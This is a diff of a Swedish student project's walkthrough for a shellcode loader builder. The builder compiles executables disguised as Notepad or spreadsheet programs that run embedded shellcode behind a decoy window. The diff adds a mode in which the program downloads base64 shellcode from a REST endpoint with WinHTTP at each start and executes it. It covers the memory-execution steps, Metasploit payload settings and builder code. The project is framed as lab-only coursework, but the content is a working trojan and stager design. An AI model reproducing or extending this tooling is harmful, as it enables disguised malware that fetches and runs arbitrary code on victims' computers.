@@ -5,11 +5,11 @@ A walk through every function of the project, what it does, and what is security
 ## What is new in version 0.2.0
 
 - **A new look, two skins are left, and the payload option stays.** The builder embeds `src/payload_demo.h`, the demo payload that opens Calculator, or a payload file of one's own: the argument `--payload`, or the button `Välj .bin-fil…` in the builder's window. With `--payload` the bytes given are embedded and run behind the window, whatever they do. **That is the technique of a trojan.** Lab only, with payloads you generated yourself and understand.
-- **The payload can come from a REST endpoint, added on 2026-12-15 in the same version number.** The teacher's requirement for the first assignment: Python's `requests` library shall be used to interact with an endpoint, any endpoint, as long as JSON can be got from it. The argument `--endpoint URL` asks the endpoint with `requests`, takes the shellcode out of the JSON and embeds the bytes exactly as `--payload` does with a file. The new file `endpoint_server.py` is a reference endpoint for the lab.
+- **The payload can come from a REST endpoint, added on 2026-12-15 in the same version number.** The teacher's requirement for the first assignment: any endpoint, as long as JSON can be got from it. `python build_loader.py --endpoint URL` builds a program that holds no payload. The address is written into the program. When the program starts, its payload thread sends one `GET` to the address with Windows' own WinHTTP, takes the field `payload` out of the JSON as base64, and runs the bytes through the same five memory steps as the demo payload. The fetch was first made at build time with Python's `requests`, and was removed the same day at the owner's decision: it belongs when the program runs, not when it is built. The builder needs no package beyond Python's standard library and Tk. The new file `endpoint_server.py` is a reference endpoint for the lab. **The endpoint program has not been run on Windows: the owner tests it in the lab VM.**
 - **The windows have the look of a current Windows program:** the Windows theme, the system font, an icon of their own, a menu bar whose commands work and a status bar.
 - **The text editor is gone.** The skin `document` (`Textredigerare.exe`) of version 0.1.0 is removed with its toolbar, the B, I and U buttons, the **Format** menu, the Calibri font, the function `toggle_effect`, the macro `IS_DOCUMENT` and the shortcuts Ctrl+B, Ctrl+I and Ctrl+U.
 - **Two skins are left:** `notes` (`Anteckningar.exe`) and `sheet` (`Kalkylark.exe`).
-- **Unchanged since 0.1.0:** `payload_thread` with its five memory steps, the line in `WinMain` that starts the payload thread, `src/payload_demo.h`, `loader.c` and `payload.h`.
+- **Unchanged since 0.1.0:** the five memory steps, now in `run_payload` with the same text `payload_thread` had, the line in `WinMain` that starts the payload thread, `src/payload_demo.h`, `loader.c` and `payload.h`.
 
 The source of the original school project and the source of version 0.2.0 were compiled with the same compiler and the same options, for both skins, normal and reference. Every section of the four programs is byte for byte the same. Removing the text editor changed no program.
 
@@ -17,17 +17,17 @@ The source of the original school project and the source of version 0.2.0 were c
 
 A **loader** is a small program that puts shellcode (the **payload**) into memory and runs it from there. This project is one, for an isolated lab only.
 
-The **decoy** is the window. While the payload runs in a thread of its own, the program shows a window that looks like a notepad or a spreadsheet. `payload_thread` (line 72 of `src/decoy_loader.c`) is the whole loader. It has five memory steps:
+The **decoy** is the window. While the payload runs in a thread of its own, the program shows a window that looks like a notepad or a spreadsheet. `run_payload` (line 88 of `src/decoy_loader.c`) is the whole loader. It has five memory steps:
 
 | Line | Step |
 | --- | --- |
-| (75) | `VirtualAlloc`: ask for memory, readable and writable |
-| (80) | `CopyMemory`: copy the payload into it |
-| (83) | `VirtualProtect`: make the memory readable and executable |
-| (90) | Call the memory as a function. **The payload runs here** |
-| (92) | `VirtualFree`: release the memory |
+| (90) | `VirtualAlloc`: ask for memory, readable and writable |
+| (95) | `CopyMemory`: copy the payload into it |
+| (98) | `VirtualProtect`: make the memory readable and executable |
+| (105) | Call the memory as a function. **The payload runs here** |
+| (107) | `VirtualFree`: release the memory |
 
-The thread starts with `CreateThread` in `WinMain`, line 577. Everything else in the C file only draws and runs the window.
+The thread, `payload_thread`, starts with `CreateThread` in `WinMain`, line 718. Without `--endpoint` it hands the payload of the file to `run_payload` at once. With `--endpoint` it first fetches the payload with `endpoint_payload()` (line 121): one `GET` to the address, status 200, the field `payload` of the JSON as base64. When that fails the thread ends without a word: the window stays and no code runs. Everything else in the C file only draws and runs the window.
 
 - [Responsibilities](#responsibilities)
 - [Part 1: `build_loader.py`](#part-1-build_loaderpy)
@@ -36,6 +36,7 @@ The thread starts with `CreateThread` in `WinMain`, line 577. Everything else in
 - [Part 4: `tests/ui_probe.c`](#part-4-testsui_probec)
 - [Part 5: `tests/test_build_loader.py`](#part-5-teststest_build_loaderpy)
 - [Part 6: `endpoint_server.py`](#part-6-endpoint_serverpy)
+- [Part 7: `src/endpoint_decode.h`](#part-7-srcendpoint_decodeh)
 - [Security review](#security-review)
 - [Weaknesses that stay in this version](#weaknesses-that-stay-in-this-version)
 
@@ -43,19 +44,21 @@ The thread starts with `CreateThread` in `WinMain`, line 577. Everything else in
 
 | File | Knows about | Does not know about |
 | --- | --- | --- |
-| `build_loader.py` | Skins, file names, where the compiler is, how to compile, how to fetch a payload from a REST endpoint (`--endpoint`) | What a payload does; how to draw a window |
-| `src/decoy_loader.c` | The window, the menus, the skins, how to run a payload | Where the payload comes from; how the file was built |
-| `payload.h` (`src/payload_demo.h`, a payload file of one's own through `--payload`, or the bytes an endpoint answered with through `--endpoint`) | Bytes | Nothing else: it holds data, no logic |
+| `build_loader.py` | Skins, file names, where the compiler is, how to compile, how to check the address of a REST endpoint (`--endpoint`) | What a payload does; how to draw a window; the payload of an endpoint: it is never fetched at build time |
+| `src/decoy_loader.c` | The window, the menus, the skins, how to run a payload, and with `--endpoint` how to fetch it from the REST endpoint with WinHTTP when the program starts | How the file was built |
+| `payload.h` (`src/payload_demo.h`, or a payload file of one's own through `--payload`) | Bytes | Nothing else: it holds data, no logic |
+| `src/endpoint_decode.h` | How to find the field `payload` in the JSON answer and how to decode base64 | Windows, the network, how to run a payload |
+| `tests/decode_probe.c` | Feeds JSON on standard input to `src/endpoint_decode.h` and prints the payload as hex | Anything else |
 | `endpoint_server.py` | How to answer `/` and `/payload` with JSON: a reference endpoint for the lab and the tests | How to build; what a payload does |
 | `src/icons/*.ico` | A picture | Nothing else |
 | `make_release.py` | Which programs to build, what to put in which ZIP | How to compile (it calls the builder) |
 | `tests/ui_probe.c` | How the window of a reference program should look and act | How the window is made; payloads |
 
-The payload is only data for the C program. The C program is only source text for the builder. A skin can be swapped without touching the payload. The payload can be swapped through the builder: with `--payload` the bytes of a file are written as `payload.h`, with `--endpoint` the bytes an endpoint answered with. The builder does not check what a payload does.
+The payload is only data for the C program. The C program is only source text for the builder. A skin can be swapped without touching the payload. The payload can be swapped through the builder: with `--payload` the bytes of a file are written as `payload.h`; with `--endpoint` no `payload.h` is written at all, the address is written into the program and the program fetches the bytes itself when it starts. The builder does not check what a payload does.
 
 ## Part 1: `build_loader.py`
 
-### Constants (lines 25 to 62)
+### Constants (lines 25 to 64)
 
 ```python
 __version__ = "0.2.0"
@@ -63,7 +66,7 @@ __version__ = "0.2.0"
 
 One place for the version number. The builder's window title, the `--version` output, the version information of every built program, the manifest and the About box of the program read it from here.
 
-`DEMO_PAYLOAD` (line 29) is `src/payload_demo.h`: the payload the builder embeds without `--payload`. `SKINS` (line 33) is a dictionary with one entry per skin, `notes` and `sheet`. Each entry has three values that are used in three different places:
+`DEMO_PAYLOAD` (line 30) is `src/payload_demo.h`: the payload the builder embeds without `--payload`. `SKINS` (line 34) is a dictionary with one entry per skin, `notes` and `sheet`. Each entry has three values that are used in three different places:
 
 | Value | Used in |
 | --- | --- |
@@ -71,27 +74,27 @@ One place for the version number. The builder's window title, the `--version` ou
 | `description` | The version information of the built file (`"Kalkylark"`) |
 | `define` | The compile option that selects the skin in the C file (`DECOY_SKIN_SHEET`) |
 
-`DEFAULT_ICONS` (line 48) gives each skin its icon file in `src/icons/`. `DEFAULT_NAMES` (line 50) gives each skin its standard file name. `PROBE_SOURCE` (line 30) is the C file of the interface test.
+`DEFAULT_ICONS` (line 49) gives each skin its icon file in `src/icons/`. `DEFAULT_NAMES` (line 51) gives each skin its standard file name. `PROBE_SOURCE` (line 31) is the C file of the interface test.
 
 ```python
 NAME_PATTERN = re.compile(r"^[A-Za-z0-9][A-Za-z0-9 _-]{0,39}$")
 ```
 
-`REFERENCE_WITH_PAYLOAD` (line 62) is the message that a reference version has no payload: `En referensversion har ingen last. Välj antingen --reference, --payload eller --endpoint.` Both `build()` and `main()` raise it.
+`REFERENCE_WITH_PAYLOAD` (line 63) is the message that a reference version has no payload: `En referensversion har ingen last. Välj antingen --reference, --payload eller --endpoint.` Both `build()` and `main()` raise it.
 
-A file name must start with a letter or digit, may then contain letters, digits, space, `_` and `-`, and be 1 to 40 characters long. Everything else is refused, including path separators, dots and colons. `RESERVED_NAMES` (line 53) lists the 22 Windows device names that cannot be file names: `CON`, `PRN`, `AUX`, `NUL`, `COM1` to `COM9` and `LPT1` to `LPT9`.
+A file name must start with a letter or digit, may then contain letters, digits, space, `_` and `-`, and be 1 to 40 characters long. Everything else is refused, including path separators, dots and colons. `RESERVED_NAMES` (line 54) lists the 22 Windows device names that cannot be file names: `CON`, `PRN`, `AUX`, `NUL`, `COM1` to `COM9` and `LPT1` to `LPT9`.
 
 **Why this is a trust boundary.** The file name decides what lands on the user's disk and what is written into the resource script and the manifest. The pattern makes sure the name cannot break out of the chosen folder or inject text into either file.
 
-### `BuildError` (line 58)
+### `BuildError` (line 59)
 
 A small exception class. Every error that the user can fix is raised as a `BuildError` with a plain message. The window shows it in a message box, the command line prints it and exits with code 2. Other exceptions are not caught: they are programming errors and should show a traceback.
 
-### `compilers()` (line 66)
+### `compilers()` (line 67)
 
 Looks for the two MinGW-w64 tools on the `PATH`, first under their Linux names, then under the names they have on Windows (`gcc`, `windres`). Returns the pair, or `None` when one is missing. The tests use the same function to skip the tests that need a compiler.
 
-### `write_payload_header(data, target)` (line 75)
+### `write_payload_header(data, target)` (line 76)
 
 Writes raw bytes as a C array: `unsigned char payload[] =`, then 16 bytes per line as `"\x.."` strings, the format of `msfvenom -f c`. The file is written as ASCII. The test `test_payload_header_keeps_every_byte` feeds it all 256 byte values three times and reads every byte back.
 
@@ -99,13 +102,13 @@ Writes raw bytes as a C array: `unsigned char payload[] =`, then 16 bytes per li
 
 ### The demo payload
 
-Without `--payload` and without `--endpoint`, `build()` copies `src/payload_demo.h` to `payload.h` in the temporary folder (line 192).
+Without `--payload` and without `--endpoint`, `build()` copies `src/payload_demo.h` to `payload.h` in the temporary folder (line 193).
 
-`demo_payload_bytes()` (line 534) reads the same file in the other direction and returns the 296 bytes of the header as `bytes`: `re.findall(r"\\x([0-9a-f]{2})", ...)` picks out every `\x..` of the header and `int(value, 16)` makes a byte of each. The reference endpoint `endpoint_server.py` serves those bytes.
+`demo_payload_bytes()` (line 544) reads the same file in the other direction and returns the 296 bytes of the header as `bytes`: `re.findall(r"\\x([0-9a-f]{2})", ...)` picks out every `\x..` of the header and `int(value, 16)` makes a byte of each. The reference endpoint `endpoint_server.py` serves those bytes.
 
 **Security note.** The builder does not look at what the bytes in `src/payload_demo.h` mean. The file is taken as it is.
 
-### `MANIFEST` and `manifest_text(exe_name)` (lines 86 and 103)
+### `MANIFEST` and `manifest_text(exe_name)` (lines 87 and 104)
 
 `MANIFEST` is the text of the application manifest with two placeholders. `manifest_text` fills in the program's name and its version as four numbers (`0.2.0.0`). Two lines in the manifest matter:
 
@@ -114,7 +117,7 @@ Without `--payload` and without `--endpoint`, `build()` copies `src/payload_demo
 
 The manifest declares no execution level. Windows then lets the program run with the rights of the user, as it does for every program without a declaration.
 
-### `resource_text(skin, exe_name, icon, reference)` (line 109)
+### `resource_text(skin, exe_name, icon, reference)` (line 110)
 
 Returns the text of the resource script: the icon, the manifest and a `VERSIONINFO` block. Four parts are interesting:
 
@@ -125,112 +128,92 @@ Returns the text of the resource script: the icon, the manifest and a `VERSIONIN
 
 The block is `040904B0`: language US English with the Unicode code page. Windows uses it to pick the strings; the texts themselves are Swedish.
 
-### `_run(command, folder)` (line 144)
+### `_run(command, folder)` (line 145)
 
 Runs one command in the given folder and captures its output. The command is a list of arguments, so no shell is involved and a file name cannot be read as a command. If the command fails, the last 1 500 characters of its message become a `BuildError`.
 
-### `build(skin, output, payload=None, icon=None, reference=False, payload_data=None)` (lines 152 and 153)
+### `build(skin, output, payload=None, icon=None, reference=False, endpoint=None)` (lines 153 and 154)
 
 The heart of the builder. In order:
 
 1. **Validate the skin.** Unknown skin: `Okänt skal`.
 2. **Validate the file name.** `.EXE` in capitals is accepted. The comparison with the reserved names is made in lowercase, so `Con.exe` is refused too.
-3. **Refuse `reference` together with a payload.** A payload file or bytes given with `payload_data`: `REFERENCE_WITH_PAYLOAD`, so `En referensversion har ingen last. Välj antingen --reference, --payload eller --endpoint.`
+3. **Refuse `reference` together with a payload.** A payload file or an address given with `endpoint`: `REFERENCE_WITH_PAYLOAD`, so `En referensversion har ingen last. Välj antingen --reference, --payload eller --endpoint.`
 4. **Find the compiler.** Missing: a message with the install command for Linux and a hint for Windows.
 5. **Check the files.** A payload file that is named must exist: `Lastfilen finns inte`. Your own icon must exist: `Ikonfilen finns inte`. Without your own icon, the skin's default icon file must exist, or the build stops with `Standardikonen finns inte`.
 6. **Refuse an empty payload file.** `Lastfilen är tom.`
 7. **Prepare the output folder.** `output.parent.mkdir(parents=True, exist_ok=True)` creates the folder for the output file if it does not exist.
-8. **In a temporary folder:** without `payload`, copy `src/payload_demo.h` to `payload.h`; with `payload`, write the bytes of the file as a C array with `write_payload_header` (neither for a reference version). Copy the icon to `app.ico` (your own, or the skin's), write `app.manifest`, write `resource.rc`, run `windres`, run `gcc`. The folder is removed when the `with` block ends, also after an error.
+8. **In a temporary folder:** without `payload` and without `endpoint`, copy `src/payload_demo.h` to `payload.h`; with `payload`, write the bytes of the file as a C array with `write_payload_header` (neither for a reference version, neither for an endpoint). Copy the icon to `app.ico` (your own, or the skin's), write `app.manifest`, write `resource.rc`, run `windres`, run `gcc`. With `endpoint` the gcc command gets `-DDECOY_ENDPOINT=L"<address>"` and the library `-lwinhttp` (lines 206 to 208). The folder is removed when the `with` block ends, also after an error.
 
 9. **Return the output path.**
 
-The new keyword `payload_data` is the last one: the bytes of the payload itself, not a path to a file. `main()` passes what `endpoint_payload()` fetched with `--endpoint`; without `--endpoint` it is `None`. So there are three sources of `payload.h`: neither `payload` nor `payload_data` gives a copy of the demo payload, `payload` gives the bytes of the file, `payload_data` gives the bytes the endpoint answered with. The two last ones take the same road, `write_payload_header()`, so a program built with `--endpoint` is built exactly like one built with `--payload`. Lines 189 to 194:
+The keyword `endpoint` is the last one: the address the program will ask, as text, or `None`. `main()` passes what `endpoint_url()` checked; without `--endpoint` it is `None`. So there are three kinds of build: neither `payload` nor `endpoint` gives a copy of the demo payload, `payload` gives the bytes of the file, and `endpoint` gives no `payload.h` at all: the program holds the address and fetches the payload itself when it starts. Lines 191 to 195:
 
 ```python
-        if not reference:
-            data = payload.read_bytes() if payload is not None else payload_data
-            if data is None:
+        if not reference and not endpoint:
+            if payload is None:
                 shutil.copyfile(DEMO_PAYLOAD, work / "payload.h")
             else:
-                write_payload_header(data, work / "payload.h")
+                write_payload_header(payload.read_bytes(), work / "payload.h")
 ```
 
-The bytes in `payload_data` are never read from a file, so steps 5 and 6 above (the file must exist and must not be empty) do not apply to them; `endpoint_payload()` has its own check that they are not empty.
+With `endpoint` the builder never sees the payload, so steps 5 and 6 above (the file must exist and must not be empty) say nothing about it. What the endpoint answers is checked by the program itself when it runs; see `endpoint_payload()` in Part 2.
 
 The output file is written with its resolved path (`output.resolve()`), so the compiler gets an absolute path even when the user gave a relative one.
 
-For a reference version the gcc command gets one more option, `-DDECOY_NO_PAYLOAD`. That is the only difference between a normal build and a reference build, apart from the missing `payload.h` and the extra line in the version information.
+For a reference version the gcc command gets one more option, `-DDECOY_NO_PAYLOAD`. That is the only difference between a normal build and a reference build, apart from the missing `payload.h` and the extra line in the version information. For an endpoint build the options `-DDECOY_ENDPOINT=L"<address>"` and `-lwinhttp` are the whole difference, apart from the missing `payload.h`.
 
 **Security note.** With `payload` the builder embeds the bytes of the file as they are, without looking at them, and the built program runs them behind the window. Build only with payloads you generated yourself and understand. A custom payload must end its own thread (`EXITFUNC=thread` in Metasploit), or the window closes as soon as the payload is done; it must be x64 shellcode in raw format; it must not expect arguments or a socket.
 
-### The payload from a REST endpoint: `endpoint_payload(url)` (lines 539 to 574)
+### The address of the REST endpoint: `endpoint_url(url)` (line 549)
 
-Two constants stand before it: `ENDPOINT_KEY = "payload"` (line 530), the name of the field in the JSON, and `ENDPOINT_LIMIT = 16 * 1024 * 1024` (line 531), the largest answer that is accepted.
+Two constants stand before it: `ENDPOINT_URL` (line 539), `http://127.0.0.1:8000/payload`, the default address of `endpoint_server.py` and the address that `Anteckningar-endpoint.exe` in the package asks, and `ENDPOINT_NAME` (line 540), `Anteckningar-endpoint.exe`, its file name. A third, `ENDPOINT_PATTERN` (line 541), is the check for ASCII without whitespace.
 
 ```python
-def endpoint_payload(url: str) -> bytes:
-    """Lasten från en REST-endpoint: GET med requests, JSON, fältet `payload` i base64.
+def endpoint_url(url: str) -> str:
+    """Kontrollerar endpointens adress och returnerar den oförändrad.
 
-    Detta är verktygets enda nätverkstrafik, och bara med --endpoint. Det byggda
-    programmet blir detsamma som med --payload: det öppnar ingen anslutning.
+    Adressen följer med i programmet, och WinHTTP läser den när programmet
+    startar. Den måste gå att skriva som en sträng i C: ASCII, inga blanksteg,
+    citattecken eller omvända snedstreck, och högst 2048 tecken.
     """
     try:
-        import base64  # importeras här, som requests: utan --endpoint behövs inget av dem
-        import requests
-    except ImportError as error:
-        raise BuildError("Python-paketet requests saknas. Installera det med: pip install requests") from error
-
-    if not url.lower().startswith(("http://", "https://")):
-        raise BuildError("Endpointen måste börja med http:// eller https://: " + url)
-    try:
-        answer = requests.get(url, timeout=10)
-    except requests.exceptions.RequestException as error:
-        raise BuildError(f"Endpointen kunde inte nås: {url} ({type(error).__name__})") from error
-    if answer.status_code != 200:
-        raise BuildError(f"Endpointen svarade med status {answer.status_code}: {url}")
-    if len(answer.content) > ENDPOINT_LIMIT:
-        raise BuildError(f"Svaret från endpointen är större än {ENDPOINT_LIMIT // (1024 * 1024)} MiB.")
-    try:
-        document = answer.json()
-    except ValueError as error:
-        raise BuildError(f"Endpointen returnerade ingen JSON: {url}") from error
-    value = document.get(ENDPOINT_KEY) if isinstance(document, dict) else None
-    if not isinstance(value, str):
-        raise BuildError(f'JSON från endpointen saknar fältet "{ENDPOINT_KEY}" med lasten som en sträng.')
-    try:
-        data = base64.b64decode(value, validate=True)
-    except ValueError as error:  # binascii.Error är en underklass till ValueError
-        raise BuildError(f'Fältet "{ENDPOINT_KEY}" är inte base64.') from error
-    if not data:
-        raise BuildError(f"Lasten från endpointen är tom: {url}")
-    return data
+        parts = urlsplit(url)
+        port = parts.port
+    except ValueError as error:  # en port som inte är ett tal
+        raise BuildError(f"Endpointens port är felaktig: {url}") from error
+    if parts.scheme not in ("http", "https") or not parts.hostname or port == 0:
+        raise BuildError(f"Endpointen måste vara en http://- eller https://-adress med en värd: {url}")
+    if len(url) > 2048 or not ENDPOINT_PATTERN.fullmatch(url) or '"' in url or "\\" in url:
+        raise BuildError("Endpointens adress får vara högst 2048 tecken, bara ASCII och inga "
+                         "blanksteg, citattecken eller omvända snedstreck.")
+    return url
 ```
 
-What a student should see in it:
+The builder does not fetch anything. It checks the address before anything is built, because the address is written into the program as a C string and read by WinHTTP when the program starts:
 
-- **One `GET`.** `requests.get(url, timeout=10)` sends one HTTP `GET` and waits at most 10 seconds for the endpoint. Nothing is sent to the endpoint except the request itself. This is the only place in the tool that opens a network connection, and it runs only with `--endpoint`.
-- **Why the imports stand inside the function.** `requests` is a package that is not part of Python, so a machine without it can still build with `--payload` or the demo payload: the `import` runs only when the function is called. `base64` stands there for the same reason, as the comment says: without `--endpoint` neither is needed. A missing package gives `ImportError`, which becomes a `BuildError` with the install command: `Python-paketet requests saknas. Installera det med: pip install requests`.
-- **The checks come in a fixed order, and each one stops with its own message.** First what needs no request, then the request, then the answer, from the outside in:
-  1. The address must start with `http://` or `https://` (small or capital letters). Otherwise `ftp://...` would be handed to `requests` without anyone knowing what happens: `Endpointen måste börja med http:// eller https://: <url>`.
-  2. The request itself. Every error of `requests` (a closed port, no route, a timeout) is a `RequestException`: `Endpointen kunde inte nås: <url> (<the name of the exception>)`, for example `(ConnectionError)` or `(ReadTimeout)`.
-  3. The status must be 200: `Endpointen svarade med status 404: <url>`.
-  4. The answer may be at most 16 MiB (`ENDPOINT_LIMIT`), so a huge answer cannot fill the memory: `Svaret från endpointen är större än 16 MiB.`
-  5. The answer must be JSON: `Endpointen returnerade ingen JSON: <url>`.
-  6. The JSON must be an object with a string in the field `payload`: `JSON från endpointen saknar fältet "payload" med lasten som en sträng.` `isinstance(document, dict)` refuses a list or a number; `isinstance(value, str)` refuses a number or a list in the field.
-  7. The field must be base64: `Fältet "payload" är inte base64.` `validate=True` makes `b64decode` refuse every other character.
-  8. The decoded bytes must not be empty: `Lasten från endpointen är tom: <url>`.
-- **Base64.** JSON is text, and shellcode is bytes, among them bytes that cannot stand in a string. Base64 turns any bytes into letters, digits, `+`, `/` and `=`: four text characters for every three bytes. `endpoint_server.py` makes that text with `base64.b64encode`, and this function turns it back with `base64.b64decode`. The text must hold base64 without line breaks.
-- **Why the conflicts are checked before any request.** `--endpoint` cannot be combined with `--payload` or `--reference`. Those two checks stand in `main()` before the call to `endpoint_payload()`, so a wrong command line ends with a message and no packet leaves the machine. `build()` checks the reference case a second time.
+1. The port must be a number: `Endpointens port är felaktig: <url>`.
+2. The address must start with `http://` or `https://` and have a host: `Endpointen måste vara en http://- eller https://-adress med en värd: <url>`.
+3. At most 2048 characters, ASCII only, no whitespace, no quotation marks and no backslashes: `Endpointens adress får vara högst 2048 tecken, ...`. Each of these could break the C string or the command line of the compiler.
 
-**Security note.** The bytes are embedded as they are, without looking at them, exactly as with `--payload`. The endpoint decides what runs behind the window, so use an endpoint you run yourself, in the isolated lab. The built program is unchanged: it opens no connection, and its import table has no network function. The request is made by the tool on the build machine.
+The function returns the address unchanged. The checks are tested by `test_endpoint_address_is_checked_before_building` (7 cases) and are made before any request because there is no request at build time.
 
-### `build_probe(output)` (line 210)
+**The security boundary is different for this program.** A program built with `--endpoint` contacts a remote endpoint and runs what the endpoint answers, every time it starts. What is still not built: a command channel, remote access to the computer, anything that sends data from the computer. The request carries the User-Agent only. `https` with a certificate the machine does not trust fails; there is no option that ignores certificate errors, on purpose.
+
+What a student should see in `endpoint_url()`:
+
+- **Base64.** JSON is text, and shellcode is bytes, among them bytes that cannot stand in a string. Base64 turns any bytes into letters, digits, `+`, `/` and `=`: four text characters for every three bytes. `endpoint_server.py` makes that text with `base64.b64encode`, and `src/endpoint_decode.h` turns it back, in C, in the built program.
+- **Why the conflicts are checked first.** `--endpoint` cannot be combined with `--payload` or `--reference`. Those two checks stand in `main()` before the address is checked, so a wrong command line ends with a message and nothing is built. `build()` checks the reference case a second time.
+
+**Security note.** With `--endpoint` the builder embeds no bytes at all: the endpoint decides what runs behind the window, every time the program starts. Use an endpoint you run yourself, in the isolated lab. Programs built without `--endpoint` open no connection, and their import table has no network function. The endpoint program opens one connection when it starts, with `WINHTTP.dll`.
+
+### `build_probe(output)` (line 215)
 
 Compiles the interface test `tests/ui_probe.c` with the same compiler: a console program, built with `-municode` because it has a `wmain`.
 
-### `gui()` (line 226)
+### `gui()` (line 231)
 
-A Tkinter window with one row per choice: skin, file name, payload and icon. The row `Last` shows the label `Demolast (öppnar Kalkylatorn)` (lines 238 and 239) and the button `Välj .bin-fil…`, which opens `choose_payload` (lines 260 to 265): a file dialog for `*.bin`. There is no field for an endpoint: `--endpoint` is for the command line only. Without a chosen file the build gets `payload=None` and the demo payload is used. The functions inside are nested because they share the window's variables.
+A Tkinter window with one row per choice: skin, file name, payload and icon. The row `Last` shows the label `Demolast (öppnar Kalkylatorn)` (lines 244 and 278) and the button `Välj .bin-fil…`, which opens `choose_payload` (lines 265 to 270): a file dialog for `*.bin`. There is no field for an endpoint: `--endpoint` is for the command line only. Without a chosen file the build gets `payload=None` and the demo payload is used. The functions inside are nested because they share the window's variables.
 
 | Function | What it does |
 | --- | --- |
@@ -238,83 +221,87 @@ A Tkinter window with one row per choice: skin, file name, payload and icon. The
 | `choose_payload` | Opens a file dialog for `*.bin` and remembers the path |
 | `choose_icon` | Opens a file dialog and remembers the path |
 | `start_build` | Asks where to save, disables the button, sets the status to "Bygger…" and starts a worker thread |
-| `work` | Runs `build` in the worker thread with what `start_build` chose (lines 293 to 295): skin, path, payload and icon. On error it hands the message to `failed`, on success the path to `finished` |
+| `work` | Runs `build` in the worker thread with what `start_build` chose (lines 298 to 300): skin, path, payload and icon. On error it hands the message to `failed`, on success the path to `finished` |
 | `failed`, `finished` | Re-enable the button and show the result. `failed` also opens a message box |
 
 **Why a worker thread.** Compiling takes seconds. In the main thread the window would freeze meanwhile. Tkinter is not thread-safe, so the worker never touches the window itself: it uses `window.after(0, ...)` to have the main thread run `failed` or `finished`.
 
 The worker thread is started with `daemon=True`, so closing the window during a build ends the program without waiting. The window has no choice for reference versions; they are made on the command line.
 
-### The visual identity in the terminal (lines 316 to 527)
+### The visual identity in the terminal (lines 321 to 536)
 
 One block gives the command line its look: the banner with the compass rose, the colour, the help menu in two languages and the status lines. It only writes to the terminal; nothing in it touches a file, the payload or the built program, except `report_built`, which reads the built file to hash it.
 
-- `AUTHOR` (line 318): the author's name, "Jennie Söderlund Lärkfors". The only non-ASCII text of the banner.
-- `PALETTE` (line 321): five roles, each with a true RGB colour and the code of the nearest of the 16 standard colours: green (compass, copyright, done), turquoise (the N, LOADER, the version, a step in progress), white (NORTHDETECT, the o), grey-blue (the S, the tagline) and red (errors only). There is no yellow, so there is no warning message.
-- `ROSE` and `NAME` (lines 325 and 328): the 13 rows of the banner, the compass rose on the left (19 characters) and the name on the right, with the FIGlet letters of `LOADER`. `NAME` has two placeholders, `{tagline}` and `{version}`. `ROSE_COLOUR` and `NAME_COLOUR` (lines 335 and 336) give each character and each row its role.
-- `TEXT` (line 338): every text of the command line in two languages, `en` and `sv`: tagline, the two sentences about the tool, the argument texts (among them the one for `--endpoint`), the four examples (the fourth builds with `--endpoint`), the status labels and the words of the build report. The error messages themselves are not here; they stay Swedish in both languages. `COLOUR_OF` (line 393) gives each status label its role: `ok` green, `info` turquoise, `fail` red.
-- `language_of(arguments)` (line 396): reads `--lang` from the arguments before argparse sees them, so that the help texts get the right language. An unknown value gives `en`; argparse then reports it and exits with code 2.
-- `_enable_vt()` (line 413): on Windows, switches the console to ANSI colour with `SetConsoleMode` through `ctypes`. Returns `False` if that fails.
-- `paint_mode()` (line 428): `'truecolor'`, `'basic'` or `None`. `None` when standard output is not a terminal, when `NO_COLOR` is set or when `TERM` is `dumb`, so redirected output never gets a colour code. True RGB on Windows and with `COLORTERM` set to `truecolor` or `24bit`; otherwise the 16 colours.
-- `paint(text, role, mode)` (line 445): the text in the colour of its role, or unchanged without a colour mode.
-- `banner(language)` (line 456): the banner as text. Width rules: from 72 characters the whole banner with 13 rows; from 50 to 71 one line, `NorthDetect Loader v<version> | <tagline>`; under 50 only `NorthDetect Loader v<version>`. `shutil.get_terminal_size()` counts redirected output as 80, so a file gets the whole banner. Colour rules: the rose follows `ROSE_COLOUR`, the rows of the name follow `NAME_COLOUR`, and the last row is split into the version (turquoise) and the copyright with the author (green).
-- `help_text(language)` (line 490): the description of the help menu: the banner, an empty line and the two sentences about the tool, filled to the width of the terminal.
-- `MenuFormatter` (line 496): the help formatter of the parser. It overrides `_fill_text` so that argparse keeps the lines of the banner and of the examples as they are written. Without it argparse would re-wrap the description and break the 13 rows of the banner into running text.
-- `report(kind, message, language)` (line 503): prints one status line: the label `[INFO ]`, `[ OK  ]` or `[FAIL ]` (Swedish `[KLART]`, `[FEL  ]`) in its colour, then the message. Errors go to standard error, everything else to standard output. `endpoint_server.py` uses the same function for its own lines.
-- `report_failure(error, language)` (line 512): prints a `BuildError`: the first line after `[FAIL ]`, the other lines after it, all on standard error.
-- `report_built(path, language)` (line 520): prints `[ OK  ] Built <path>`, then `File`, `Size` and `SHA-256` on a line each (Swedish `Fil`, `Storlek`). The hash is computed from the whole built file.
+- `AUTHOR` (line 323): the author's name, "Jennie Söderlund Lärkfors". The only non-ASCII text of the banner.
+- `PALETTE` (line 326): five roles, each with a true RGB colour and the code of the nearest of the 16 standard colours: green (compass, copyright, done), turquoise (the N, LOADER, the version, a step in progress), white (NORTHDETECT, the o), grey-blue (the S, the tagline) and red (errors only). There is no yellow, so there is no warning message.
+- `ROSE` and `NAME` (lines 330 and 333): the 13 rows of the banner, the compass rose on the left (19 characters) and the name on the right, with the FIGlet letters of `LOADER`. `NAME` has two placeholders, `{tagline}` and `{version}`. `ROSE_COLOUR` and `NAME_COLOUR` (lines 340 and 341) give each character and each row its role.
+- `TEXT` (line 343): every text of the command line in two languages, `en` and `sv`: tagline, the two sentences about the tool, the argument texts (among them the one for `--endpoint`), the four examples (the fourth builds with `--endpoint`), the status labels and the words of the build report. The error messages themselves are not here; they stay Swedish in both languages. `COLOUR_OF` (line 402) gives each status label its role: `ok` green, `info` turquoise, `fail` red.
+- `language_of(arguments)` (line 405): reads `--lang` from the arguments before argparse sees them, so that the help texts get the right language. An unknown value gives `en`; argparse then reports it and exits with code 2.
+- `_enable_vt()` (line 422): on Windows, switches the console to ANSI colour with `SetConsoleMode` through `ctypes`. Returns `False` if that fails.
+- `paint_mode()` (line 437): `'truecolor'`, `'basic'` or `None`. `None` when standard output is not a terminal, when `NO_COLOR` is set or when `TERM` is `dumb`, so redirected output never gets a colour code. True RGB on Windows and with `COLORTERM` set to `truecolor` or `24bit`; otherwise the 16 colours.
+- `paint(text, role, mode)` (line 454): the text in the colour of its role, or unchanged without a colour mode.
